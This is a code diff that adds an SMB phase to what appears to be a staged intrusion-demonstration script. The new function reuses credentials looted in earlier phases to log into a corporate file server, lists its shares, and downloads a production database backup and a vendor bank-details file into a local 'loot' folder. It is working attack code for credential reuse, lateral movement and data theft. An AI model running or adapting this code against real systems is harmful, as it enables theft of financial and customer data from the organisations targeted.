@@ -146,6 +146,30 @@ def phase_ssh(creds):
     c.close()
 
 
+def phase_smb(creds):
+    say("\n[4c] The finance file server: list shares, grab files (SMB)", "b")
+    try:
+        from impacket.smbconnection import SMBConnection
+        port = int(os.environ.get("SMB_PORT", 445))
+        conn = SMBConnection(T, T, sess_port=port, timeout=10)
+        conn.login(creds[0], creds[1], domain="CORP")
+        shares = [s["shi1_netname"][:-1] for s in conn.listShares()]
+        say("  shares: " + ", ".join(shares), "d")
+        for share in ("FINANCE", "BACKUPS"):
+            names = [f.get_longname() for f in conn.listPath(share, "*") if f.get_longname() not in (".", "..")]
+            say(f"  \\\\{share}: " + ", ".join(names), "d")
+            pause(0.4)
+        LOOT.mkdir(exist_ok=True)
+        for share, name in (("BACKUPS", "acme_prod_2024-12-03.sql"), ("FINANCE", "Vendor_Bank_Details.txt")):
+            with open(LOOT / name, "wb") as f:
+                conn.getFile(share, name, f.write)
+            say(f"  downloaded \\\\{share}\\{name} ({(LOOT / name).stat().st_size} bytes)", "y")
+        conn.logoff()
+    except Exception as e:
+        say(f"  SMB failed: {type(e).__name__}: {e}", "r")
+    pause(0.8)
+
+
 def phase_payroll():
     say("\n[4b] Try the payroll admin from notes.txt on the real app", "b")
     try:
@@ -234,6 +258,7 @@ if __name__ == "__main__":
     phase_login(s)
     creds = phase_loot(s)
     phase_ssh(creds)
+    phase_smb(creds)
     phase_payroll()
     if not args.skip_bait:
         phase_open_bait()
